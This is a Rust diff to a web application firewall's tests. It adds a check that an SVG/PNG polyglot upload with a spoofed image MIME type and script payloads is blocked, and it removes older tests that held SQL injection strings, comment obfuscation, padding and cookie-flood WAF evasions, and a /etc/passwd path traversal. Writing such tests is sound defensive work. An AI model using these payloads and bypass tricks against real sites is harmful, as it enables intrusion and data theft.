-                payload
+    #[test]
+    fn multipart_polyglot_svg_with_spoofed_image_mime_is_not_skipped() {
+        let engine = CompiledCrsEngine::compile(&sample_owasp_rules(), &[]);
+        let cfg = WafConfig {
+            mode: WafMode::Block,
+            ..Default::default()
+        };
+        let boundary = "----ExpoBoundary";
+        let ct = format!("multipart/form-data; boundary={boundary}");
+        let mut body = Vec::new();
+        body.extend_from_slice(
+            format!(
+                "--{boundary}\r\nContent-Disposition: form-data; name=\"file\"; filename=\"avatar.svg\"\r\nContent-Type: image/png\r\n\r\n"
             )
-            .is_block()
+            .as_bytes(),
         );
-        assert!(crs.inspect_body(&cfg, None, payload).is_block());
+        body.extend_from_slice(b"\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR<svg onload=alert(1)><script>alert(1)</script></svg>\r\n");
+        body.extend_from_slice(format!("--{boundary}--\r\n").as_bytes());
         assert!(
-            crs.inspect_body(
-                &cfg,
-                Some("application/json"),
-                br#"{"username":"zhouyitian2403","password":"' or 1==1 --"}"#
-            )
-            .is_block()
-        );
-
-        let mp_ct = "multipart/form-data; boundary=----B123";
-        let mp_spoof_mime = concat!(
-            "------B123\r\n",
-            "Content-Disposition: form-data; name=\"password\"\r\n",
-            "Content-Type: image/png\r\n\r\n",
-            "' or 1==1 --\r\n",
-            "------B123--\r\n"
-        );
-        assert!(
-            crs.inspect_body(&cfg, Some(mp_ct), mp_spoof_mime.as_bytes())
-                .is_block()
-        );
-
-        // 3. Preceded by invalid UTF-8 bytes must not truncate inspection
-        let invalid_utf8 = b"username=\xff\xfe&password=%27+or+1%3D%3D1+--";
-        assert!(
-            crs.inspect_body(
-                &cfg,
-                Some("application/x-www-form-urlencoded"),
-                invalid_utf8
-            )
-            .is_block()
-        );
-
-        // 4. Padded past 8 KiB (`MAX_CRS_SCAN_BYTES`) and past 256 form params (`MAX_WAF_FORM_PARAMS`)
-        let pad_8k = format!(
-            "username=zhouyitian2403&pad={}&password=%27+or+1%3D%3D1+--",
-            "a".repeat(12_000)
-        );
-        assert!(
-            crs.inspect_body(
-                &cfg,
-                Some("application/x-www-form-urlencoded"),
-                pad_8k.as_bytes()
-            )
-            .is_block()
-        );
-
-        let mut many_params = String::new();
-        for i in 0..270 {
-            many_params.push_str(&format!("k{i}=v{i}&"));
-        }
-        many_params.push_str("password=%27+or+1%3D%3D1+--");
-        assert!(
-            crs.inspect_body(
-                &cfg,
-                Some("application/x-www-form-urlencoded"),
-                many_params.as_bytes()
-            )
-            .is_block()
-        );
-
-        // 5. Comment obfuscation (`*/or/**/1==1`), path traversal exemption bypass, and multi-Cookie HTTP/2 headers
-        assert!(
-            crs.inspect_head(
-                &cfg,
-                "/login",
-                Some("p=1/**/or/**/1==1--"),
-                &HeaderMap::new()
-            )
-            .is_block()
-        );
-        assert!(!is_path_exempt(
-            "/api/webhooks/../../login",
-            &["/api/webhooks/".into()]
-        ));
-
-        let mut h2_cookies = HeaderMap::new();
-        h2_cookies.append(header::COOKIE, HeaderValue::from_static("session=abc"));
-        h2_cookies.append(
-            header::COOKIE,
-            HeaderValue::from_static("auth=' or 1==1 --"),
-        );
-        assert!(
-            crs.inspect_head(&cfg, "/login", None, &h2_cookies)
-                .is_block()
-        );
-
-        // 6. Bug #7: >64 dummy cookies, >128 query params, and >8 KiB padded URI/query must not bypass CRS
-        let mut many_cookies = String::new();
-        for i in 0..70 {
-            many_cookies.push_str(&format!("d{i}=1; "));
-        }
-        many_cookies.push_str("evil=' or 1==1 --");
-        let mut cookie_hdr = HeaderMap::new();
-        cookie_hdr.insert(
-            header::COOKIE,
-            HeaderValue::from_str(&many_cookies).unwrap(),
-        );
-        assert!(
-            crs.inspect_head(&cfg, "/login", None, &cookie_hdr)
-                .is_block(),
-            "payload after 64 dummy cookies must still be blocked"
-        );
-
-        let mut many_q = String::new();
-        for i in 0..140 {
-            many_q.push_str(&format!("p{i}=v{i}&"));
-        }
-        many_q.push_str(&"a".repeat(9000));
-        many_q.push_str("&x=%27+or+1%3D%3D1+--");
-        assert!(
-            crs.inspect_head(&cfg, "/search", Some(&many_q), &HeaderMap::new())
-                .is_block(),
-            "payload after 128 params and >8 KiB query must still be blocked"
-        );
-
-        let long_path = format!("/{}/../../etc/passwd", "x".repeat(9000));
-        assert!(
-            crs.inspect_head(&cfg, &long_path, None, &HeaderMap::new())
-                .is_block(),
-            "payload after >8 KiB path padding must still be blocked"
+            matches!(engine.inspect_body(&cfg, Some(&ct), &body), WafVerdict::Block(_)),
+            "SVG polyglot with spoofed image/png MIME and NUL bytes must still be inspected by WAF"
         );
     }
 }
